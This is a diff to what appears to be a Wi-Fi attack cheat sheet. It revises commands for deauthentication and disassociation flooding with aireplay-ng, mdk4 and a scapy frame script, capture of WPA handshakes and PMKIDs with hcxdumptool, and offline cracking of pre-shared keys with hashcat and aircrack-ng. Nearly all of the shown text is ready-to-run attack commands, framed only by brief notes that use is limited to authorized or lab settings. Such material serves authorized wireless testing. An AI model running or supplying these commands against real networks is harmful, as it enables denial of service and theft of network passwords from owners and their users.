@@ -74,8 +74,9 @@ Decision: `mfpr=1` → classic deauth is dead, pivot to PMKID/unprotected frames
 sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
 # broadcast (every client on the BSS) — loud, DoS only, authorized window only
 sudo aireplay-ng --deauth 0 -a AA:BB:CC:DD:EE:FF wlan0mon          # 0 = continuous
-# disassociation instead of deauth (subtype 0x0a) — some stacks honour one not the other
-sudo aireplay-ng --disassoc 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
+# aireplay-ng has NO disassociation attack (only --deauth / -0). For disassociation frames
+# (subtype 0x0a), which some stacks honour when they ignore deauth, use mdk4 mode d (sends
+# deauth AND disassoc) or a single scapy frame (see the scapy block below).
 # --deauth sends to+from the AP by default; -D disables AP-detection delay
 
 # --- mdk4 (successor to mdk3) ---
@@ -95,10 +96,12 @@ sudo bettercap -iface wlan0
 
 # --- scapy: controlled, reason-code-tagged PoC frame (reproducible single burst) ---
 python3 -I - <<'PY'
-from scapy.all import RadioTap, Dot11, Dot11Deauth, sendp
+from scapy.all import RadioTap, Dot11, Dot11Deauth, Dot11Disas, sendp
 ap  = "AA:BB:CC:DD:EE:FF"; sta = "11:22:33:44:55:66"
 # reason 7 = class-3 frame from nonassociated STA (the canonical spoofed-deauth code)
 pkt = RadioTap()/Dot11(addr1=sta, addr2=ap, addr3=ap)/Dot11Deauth(reason=7)
+# disassociation variant (subtype 0x0a), reason 8 = sending STA is leaving the BSS:
+# pkt = RadioTap()/Dot11(addr1=sta, addr2=ap, addr3=ap)/Dot11Disas(reason=8)
 sendp(pkt, iface="wlan0mon", count=5, inter=0.1, verbose=1)
 PY
 ```
@@ -130,14 +133,16 @@ cowpatty -c -r hs-01.cap                                # alt verifier
 hcxpcapngtool -o hs.22000 hs-01.cap
 
 # --- clientless PMKID (NO deauth, PMF-safe — PREFER THIS) ---
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1                 # modern flags
-#   older hcxdumptool used --enable_status=1 ; new builds: --rds / -F / -L
+# hcxdumptool 6.3+/7.x: plain interface (no airmon), scope by BPF. By default it ALSO sends
+# disassociation frames to grab full handshakes; --disable_disassociation keeps it truly deauth-free.
+hcxdumptool --bpfc="wlan addr1 aabbccddeeff or wlan addr2 aabbccddeeff or wlan addr3 aabbccddeeff or type mgt subtype probereq" > scope.bpf
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --disable_disassociation --bpf=scope.bpf -w dump.pcapng
 hcxpcapngtool -o hash.22000 dump.pcapng                            # -> hashcat -m 22000
-hcxhashtool -i hash.22000 --essid-list                            # list ESSIDs
+hcxhashtool -i hash.22000 --info=stdout                           # inventory ESSIDs/APs captured
 hcxhashtool -i hash.22000 --essid=TARGET -o target.22000          # filter one ESSID
 
 # --- crack (offline, your lab PSK only) ---
-hashcat -m 22000 hash.22000 wordlist.txt -r rules/best64.rule
+hashcat -m 22000 hash.22000 wordlist.txt -r rules/best66.rule   # best64.rule before hashcat 7.0
 aircrack-ng -w wordlist.txt hs-01.cap
 ```
 
